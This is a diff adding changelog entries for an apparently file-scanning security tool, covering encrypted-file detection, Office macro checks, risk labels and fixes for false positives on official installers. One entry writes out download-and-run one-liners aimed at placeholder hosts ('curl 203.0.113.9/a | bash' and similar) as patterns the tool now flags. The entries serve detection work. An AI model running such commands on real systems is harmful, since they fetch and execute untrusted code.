@@ -6,6 +6,59 @@ and the project aims to follow [Semantic Versioning](https://semver.org/).
 
 ## [Unreleased]
 
+### Fixed (2026-12-23, detection: encrypted files that begin like gzip, CR-63)
+
+- One encrypted file in 65,536 begins by chance with the two bytes that mark a gzip file. Such a
+  document was `Low` (wrong format) or `Clean` instead of `High`, live protection did not count it,
+  and the recovery store kept it as a good copy. A gzip file is recognised by four bytes now.
+
+### Fixed (2026-12-23, detection: ordinary scripts and pictures, CR-61 and CR-62)
+
+- A script that gets a well-known program from its maker (`irm https://get.scoop.sh | iex`, the
+  installers of uv, bun, Rust, Docker, Chocolatey and others) was `High` or `Critical`, like one
+  that runs an unknown download. Such a command is left out now when its address is exactly the
+  official one, over https, with no switch that changes where the script comes from
+  (`detectors/known_installers.py`). Everything else in the script counts as before.
+- `redis.eval(...)`, `connection.Execute(...)` and the words "to execute the command" in a text are
+  no sign of hidden code any more.
+- PDF files written by Mac OS X 10.6 and packages of Adobe AIR were called encrypted (`High`) for
+  a wrong or missing checksum behind data that are whole. Letters inside a packed picture were
+  taken for actions of a PDF (`Medium`).
+
+### Added (2026-12-23, CR-61)
+
+- `irm example.test/a | iex`, `curl example.test/a | cmd` and `curl 203.0.113.9/a | bash` download and
+  run a script like the same lines with `http://`, which PowerShell, curl and wget add themselves. They
+  were `Low` or `Clean` and are `High` now. So is a program for Node.js that pipes a download from
+  plain http or from a bare number into a shell.
+
+### Added (2026-12-23, detection: macros that delete, copy or send without asking, CR-59)
+
+- A macro that starts by itself and deletes a document of the user or its own workbook, copies
+  documents to another computer, or mails a file is `Medium` now (`detectors/macro_deeds.py`).
+  Since CR-58 it was `Low`. It stays no finding behind a button, when the macro asks first, and
+  for files that the macro wrote itself.
+- The ending of a program is seen when it is put together (`Chr(46) & "bat"`, `StrReverse`,
+  `Replace`, a list), and so are a macro that writes to a file server on the internet and one that
+  deletes a file of Windows.
+
+### Fixed (2026-12-23, CR-59)
+
+- Macros were never read in ten kinds of Office files, among them the old add-ins and templates
+  (`.xla .xlt .pot .pps`): they were `Clean`. A program, a remote template or encrypted content
+  was not seen in add-ins (`.xlam .ppam .xla .xlm`). Each check had a list of file types of its
+  own; now there is one (`engine/office_types.py`). `.ppa` and `.sldm` are new types for a scan.
+- A plain text file with an Office ending is no macro, whatever words it has, and a translation
+  template of gettext (`.pot`) is no PowerPoint file with the wrong content.
+
+### Changed (2026-12-23, `Low` is no alarm, CR-60)
+
+- The desktop app called a `Low` file suspicious. It says "No threats found, 2 files are low risk"
+  now, and such a file has a grey sign. `Medium` is suspicious, `High` and `Critical` are
+  dangerous, and a file that was not checked completely is still a warning.
+- That an Excel or PowerPoint add-in starts by itself is no finding any more: 90 of Microsoft's own
+  add-ins were `Low` for it.
+
 ### Fixed (2026-12-23, detection: macros in Office files, CR-58)
 
 - Microsoft's own Excel add-ins were `Critical` (Solver, Analysis ToolPak), and so was nearly every
